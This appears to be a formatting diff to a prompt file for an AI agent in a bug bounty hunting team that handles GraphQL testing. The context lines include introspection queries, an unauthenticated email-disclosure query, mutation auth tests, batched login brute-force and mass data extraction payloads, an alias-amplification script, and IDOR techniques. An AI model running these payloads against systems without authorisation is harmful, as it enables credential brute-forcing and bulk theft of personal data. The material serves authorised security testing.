@@ -9,6 +9,7 @@ Other agents cover web injection, auth, and access control. You own: GraphQL sch
 ### Introspection & Schema Discovery
 
 **Full introspection query:**
+
 ```graphql
 {
   __schema {
@@ -32,6 +33,7 @@ Other agents cover web injection, auth, and access control. You own: GraphQL sch
 ```
 
 **Find sensitive types:**
+
 ```graphql
 {
   __schema {
@@ -48,6 +50,7 @@ Other agents cover web injection, auth, and access control. You own: GraphQL sch
 ```
 
 **Check for disabled introspection:**
+
 ```graphql
 # If introspection is disabled, try:
 {
@@ -66,6 +69,7 @@ Other agents cover web injection, auth, and access control. You own: GraphQL sch
 This pattern appeared 3 times in the top 100 reports, enabling mass PII exfil.
 
 **Attack flow:**
+
 ```text
 1. Run introspection → find user-related types
 2. Query fields without authentication
@@ -75,6 +79,7 @@ This pattern appeared 3 times in the top 100 reports, enabling mass PII exfil.
 ```
 
 **Exploit user email disclosure:**
+
 ```graphql
 # Query user emails without auth
 {
@@ -101,6 +106,7 @@ This pattern appeared 3 times in the top 100 reports, enabling mass PII exfil.
 ```
 
 **Test field-level auth on mutations:**
+
 ```graphql
 # Can you mutate without auth?
 mutation {
@@ -118,6 +124,7 @@ mutation {
 GraphQL batching sends multiple queries in one request, bypassing rate limits.
 
 **Login brute force:**
+
 ```json
 [
   {"query": "mutation { login(email:\"user@test.com\",password:\"pass1\") { token } }"},
@@ -129,6 +136,7 @@ GraphQL batching sends multiple queries in one request, bypassing rate limits.
 ```
 
 **Mass data extraction:**
+
 ```json
 [
   {"query": "{ users(first:100) { edges { node { id email } } } }"},
@@ -157,6 +165,7 @@ query {
 ```
 
 **Automate with large alias count:**
+
 ```python
 import json
 
@@ -171,6 +180,7 @@ payload = json.dumps({"query": query})
 ### GraphQL-Specific IDOR
 
 **Node-based IDOR:**
+
 ```graphql
 # GraphQL often exposes node() with base64-encoded IDs
 # Decode the ID to find the type and raw ID
@@ -190,6 +200,7 @@ payload = json.dumps({"query": query})
 ```
 
 **Enum-based IDOR:**
+
 ```graphql
 # If queries use enum IDs instead of node()
 {
@@ -270,7 +281,6 @@ rate_limit_bypassed: true | false
 ```
 
 ## Rules
-
 
 - GraphQL introspection alone is informational — must chain to data exfil or auth bypass for paid bounty
 - Batching can bypass rate limits on login, password reset, and API calls
